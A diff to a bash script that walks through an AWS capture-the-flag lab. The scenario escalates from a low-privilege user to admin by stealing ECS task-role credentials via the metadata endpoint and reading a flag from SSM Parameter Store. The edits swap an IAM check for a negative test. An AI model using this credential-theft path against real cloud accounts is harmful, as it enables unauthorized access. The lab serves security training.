@@ -168,14 +168,22 @@ ACCOUNT_ID=$(aws sts get-caller-identity --query 'Account' --output text)
 echo "Account ID: $ACCOUNT_ID"
 echo -e "${GREEN}Completed: Retrieved account ID${NC}\n"
 
-# Step 4: Verify we don't have admin permissions yet
-echo -e "${YELLOW}Step 4: Verifying we don't have admin permissions yet${NC}"
-echo "Attempting to list IAM users (should fail)..."
-show_cmd "Attacker" "aws iam list-users --max-items 1"
-if aws iam list-users --max-items 1 &> /dev/null; then
-    echo -e "${RED}WARNING: Unexpectedly have admin permissions already${NC}"
+# Step 4: Confirm starting principal cannot read the SSM flag
+# Negative test: the starting principal must NOT be able to read the CTF flag
+# (it has no ssm:GetParameter). This replaces the old iam list-users check,
+# which broke once situational-awareness recon permissions were granted.
+echo -e "${YELLOW}Step 4: Confirming starting principal cannot read SSM flag (expect AccessDenied)${NC}"
+FLAG_PARAM_NAME="/pathfinding-labs/flags/ecs-006-to-admin"
+use_starting_user_creds
+show_cmd "Attacker" "aws ssm get-parameter --name $FLAG_PARAM_NAME --region $AWS_REGION"
+PROVE_CANT_OUTPUT=$(aws ssm get-parameter --name "$FLAG_PARAM_NAME" --region "$AWS_REGION" 2>&1 || true)
+echo "$PROVE_CANT_OUTPUT"
+if echo "$PROVE_CANT_OUTPUT" | grep -q "AccessDenied\|is not authorized"; then
+    echo -e "${GREEN}Completed: Confirmed cannot read the CTF flag without escalating (as expected)${NC}"
 else
-    echo -e "${GREEN}Completed: Confirmed cannot list IAM users (as expected)${NC}"
+    echo -e "${RED}ERROR: Starting principal read the SSM flag without escalating.${NC}"
+    echo -e "${RED}Remove ssm:GetParameter from the starting principal's Terraform IAM policy.${NC}"
+    exit 1
 fi
 echo ""
 
@@ -393,24 +401,13 @@ if [ -n "$STOLEN_ACCESS_KEY" ] && [ -n "$STOLEN_SECRET_KEY" ] && [ -n "$STOLEN_S
     fi
     echo ""
 
-    # Step 10: Verify admin access by listing IAM users
-    echo -e "${YELLOW}Step 10: Verifying administrator access${NC}"
-    echo "Attempting to list IAM users..."
 
-    show_cmd "Attacker" "aws iam list-users --max-items 3 --output table"
-    if aws iam list-users --max-items 3 --output table; then
-        echo -e "${GREEN}Completed: Successfully listed IAM users!${NC}"
-        echo -e "${GREEN}ADMIN ACCESS CONFIRMED${NC}"
-    else
-        echo -e "${RED}Failed to list users - credentials may have expired or lack permissions${NC}"
-        exit 1
-    fi
     echo ""
 
-    # Step 11: Capture the CTF flag
+    # Step 10: Capture the CTF flag
     # [EXPLOIT] The stolen task role credentials have AdministratorAccess, which grants
     # ssm:GetParameter implicitly. Use those credentials to read the scenario flag.
-    echo -e "${YELLOW}Step 11: Capturing CTF flag from SSM Parameter Store${NC}"
+    echo -e "${YELLOW}Step 10: Capturing CTF flag from SSM Parameter Store${NC}"
     FLAG_PARAM_NAME="/pathfinding-labs/flags/ecs-006-to-admin"
     show_attack_cmd "Attacker (task role)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
     FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
@@ -467,7 +464,7 @@ else
     echo "1. Use the execute-command shown above to shell into the ECS task"
     echo "2. Retrieve credentials from the metadata endpoint"
     echo "3. Export them as AWS_ACCESS_KEY_ID, AWS_SECRET_ACCESS_KEY, AWS_SESSION_TOKEN"
-    echo "4. Verify admin access with: aws iam list-users"
+    echo "4. Escalation proven by reading the CTF flag from SSM"
 fi
 
 echo ""
